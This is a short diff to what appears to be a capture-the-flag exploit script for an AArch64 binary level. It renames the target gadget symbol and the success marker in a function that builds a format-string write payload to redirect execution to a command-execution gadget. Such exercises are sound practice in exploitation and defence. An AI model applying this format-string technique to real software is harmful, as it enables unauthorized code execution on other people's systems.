@@ -29,7 +29,7 @@ def run_level12() -> bool:
             io.close()
             continue
 
-        tgt = pie + elf.symbols["gadget_exec_cmd"]
+        tgt = pie + elf.symbols["gadget_exec_cmd_lv12"]
         # 上位 2 バイトは 0x0000 のままなので 3 ハーフだけ書く。ポインタは buf+64 に並べる。
         payload = fmtpayload.build_payload(
             tgt, [buf + 272 + 2 * i for i in range(3)],
@@ -43,7 +43,7 @@ def run_level12() -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-150:])
-        return "PWNED_AARCH64" in out
+        return "PWNED_AARCH64_LV12" in out
     return False
 
 
